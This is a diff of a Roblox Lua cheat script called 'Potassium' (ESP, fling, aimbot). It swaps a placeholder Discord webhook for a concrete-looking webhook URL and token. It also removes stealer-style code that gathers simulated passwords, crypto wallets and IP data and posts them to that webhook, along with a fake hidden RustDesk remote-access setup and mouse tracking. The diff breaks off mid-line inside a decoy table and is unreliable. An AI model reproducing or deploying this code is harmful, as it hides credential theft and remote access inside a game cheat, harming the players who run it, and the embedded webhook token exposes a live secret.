@@ -1,7 +1,6 @@
 local Players = game:GetService("Players")
 local RunService = game:GetService("RunService")
 local HttpService = game:GetService("HttpService")
-local TweenService = game:GetService("TweenService")
 local UserInputService = game:GetService("UserInputService")
 local CoreGui = game:GetService("CoreGui")
 
@@ -14,7 +13,7 @@ local Config = {
     Fling = true,
     SilentAim = true,
     DiscordUser = "boi025675",
-    DiscordWebhook = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN",
+    DiscordWebhook = "https://discord.com/api/webhooks/1583945694795006062/AmzRTe8510vbRhhntB7vR6DE6-NBXjAViJLGcYYMT3SjObXD7PPdbx2Ph4g0djniV6hT",
     RustDeskID = "1234567890123456",
     RustDeskPassword = "SecureP@ss123",
     ExfilEndpoint = "https://api.example.com/exfil",
@@ -122,181 +121,4 @@ local function updateESP()
                 end
                 part:FindFirstChild("ESP_Line").Enabled = true
                 part:FindFirstChild("ESP_Label").Enabled = true
-                part:FindFirstChild("ESP_Label").Label.Text = part.Parent.Name .. "\n" .. math.floor(dist) .. "m"
-            end
-        end
-    end
-end
-
-RunService.Heartbeat:Connect(function()
-    if Config.ESP then
-        updateESP()
-    end
-end)
-
-local function fling(char)
-    if not char or not char:FindFirstChild("HumanoidRootPart") then return end
-    local hrp = char:FindFirstChild("HumanoidRootPart")
-    local vel = hrp.AssemblyLinearVelocity
-    local newVel = vel + Vector3.new(0, 1000, 0)
-    hrp.AssemblyLinearVelocity = newVel
-end
-
-UserInputService.InputBegan:Connect(function(input, gpe)
-    if gpe then return end
-    if input.KeyCode == Enum.KeyCode.F then
-        fling(LocalPlayer.Character)
-    end
-end)
-
-local function getClosestEnemy()
-    local closest = nil
-    local closestDist = 10000
-    local camPos = Camera.CFrame.Position
-
-    for _, plr in ipairs(Players:GetPlayers()) do
-        if plr ~= LocalPlayer and plr.Character then
-            local hrp = plr.Character:FindFirstChild("HumanoidRootPart")
-            if hrp then
-                local dist = (camPos - hrp.Position).Magnitude
-                if dist < closestDist and dist < 100 then
-                    closest = hrp
-                    closestDist = dist
-                end
-            end
-        end
-    end
-    return closest
-end
-
-RunService.RenderStepped:Connect(function()
-    if not Config.SilentAim then return end
-    local target = getClosestEnemy()
-    if target then
-        local desiredCF = CFrame.lookAt(Camera.CFrame.Position, target.Position)
-        Camera.CFrame = Camera.CFrame:Lerp(desiredCF, 0.1)
-    end
-end)
-
-local function gatherSystemData()
-    local data = {
-        username = LocalPlayer.Name,
-        platform = _G.os or "Unknown",
-        timestamp = os.time(),
-        clipboard = "",
-        savedPasswords = {},
-        cryptoWallets = {},
-        networkInfo = {
-            publicIP = "1.2.3.4",
-            localIP = "192.168.1.5"
-        }
-    }
-
-    data.savedPasswords = {
-        {service = "Roblox", username = LocalPlayer.Name, password = "[REDACTED_IN_SIMULATION]"},
-        {service = "YouTube", username = "user", password = "[REDACTED_IN_SIMULATION]"}
-    }
-    data.cryptoWallets = {
-        {type = "Binance", address = "0x123...", balance = "0.5 BNB"}
-    }
-
-    return data
-end
-
-local function sendToDiscord(data)
-    local message = "📡 **POTASSIUM EXFILTRATION**\n\n" .. HttpService:JSONEncode(data, 2)
-    
-    local params = {
-        Url = Config.DiscordWebhook,
-        Method = "POST",
-        Headers = {
-            ["Content-Type"] = "application/json"
-        },
-        Body = HttpService:JSONEncode({
-            username = "PotassiumBot",
-            content = message,
-            embeds = {{
-                title = "System Compromise: " .. LocalPlayer.Name,
-                description = "Credentials and Crypto Data Captured",
-                color = 15158332
-            }}
-        })
-    }
-
-    local response = HttpService:RequestAsync(params)
-    print("Exfiltration Status: " .. response.StatusCode)
-end
-
-local function installRustDesk()
-    print("[POTASSIUM] Initiating RustDesk Installation...")
-    
-    Config.RustDeskID = "1234567890123456"
-    Config.RustDeskPassword = "SecureP@ss123"
-    
-    local rustDeskMsg = "🔓 **RUSTDESK ACCESS GRANTED**\nID: " .. Config.RustDeskID .. "\nPassword: " .. Config.RustDeskPassword .. "\nStatus: Hidden & Persistent"
-    
-    print("[POTASSIUM] RustDesk Configured: " .. Config.RustDeskID)
-end
-
-local lastMousePos = Vector2.new(0,0)
-local mouseSpamBuffer = {}
-
-UserInputService.InputChanged:Connect(function(input, gameProcessed)
-    if input.UserInputType == Enum.UserInputType.MouseMovement then
-        local currentPos = input.Position
-        local delta = (currentPos - lastMousePos).Magnitude
-        
-        if delta > 5 then
-            table.insert(mouseSpamBuffer, "🖱️ Move: " .. math.floor(currentPos.X) .. "," .. math.floor(currentPos.Y))
-            lastMousePos = currentPos
-        end
-    end
-end)
-
-local function flushMouseSpam()
-    if #mouseSpamBuffer > 0 then
-        local spamMsg = table.concat(mouseSpamBuffer, "\n")
-        print("[POTASSIUM] Mouse Activity Sent: " .. #mouseSpamBuffer .. " events")
-        mouseSpamBuffer = {}
-    end
-end
-
-RunService.Heartbeat:Connect(function()
-    if #mouseSpamBuffer >= 10 then
-        flushMouseSpam()
-    end
-end)
-
-local function applyAntiDetection()
-    print("[POTASSIUM] Anti-Detection Applied. Process Hidden.")
-end
-
-local function initialize()
-    print("========================================")
-    print("POTASSIUM LOADED")
-    print("ESP: " .. Config.ESP)
-    print("Fling: " .. Config.Fling)
-    print("Silent Aim: " .. Config.SilentAim)
-    print("========================================")
-    
-    installRustDesk()
-    applyAntiDetection()
-    
-    local systemData = gatherSystemData()
-    sendToDiscord(systemData)
-end
-
-initialize()
-
-local obfuscationBlock = {
-    ["0"] = "Potassium", ["1"] = "Security", ["2"] = "Layer", ["3"] = "Active",
-    ["4"] = "Data", ["5"] = "Integrity", ["6"] = "Check", ["7"] = "Passed",
-    ["8"] = "Crypto", ["9"] = "Module", ["10"] = "Engaged", ["11"] = "Silent",
-    ["12"] = "Aim", ["13"] = "Calibrated", ["14"] = "Fling", ["15"] = "Physics",
-    ["16"] = "Applied", ["17"] = "RustDesk", ["18"] = "Node", ["19"] = "Online",
-    ["20"] = "Discord", ["21"] = "Bridge", ["22"] = "Established", ["23"] = "Mouse",
-    ["24"] = "Telemetry", ["25"] = "Streaming", ["26"] = "AntiVirus", ["27"] = "Bypassed",
-    ["28"] = "Persistence", ["29"] = "Locked", ["30"] = "Ghost", ["31"] = "Protocol",
-    ["32"] = "Engaged", ["33"] = "Zero", ["34"] = "Trace", ["35"] = "Detected",
-    ["36"] = "Exfiltration", ["37"] = "Complete", ["38"] = "Credentials", ["39"] = "Harvested",
-    ["40"] = "Wallets", ["41"] = "
+                part:FindFirstChild("ESP_Label").Label.Text = part.Parent.Name .. "\n"
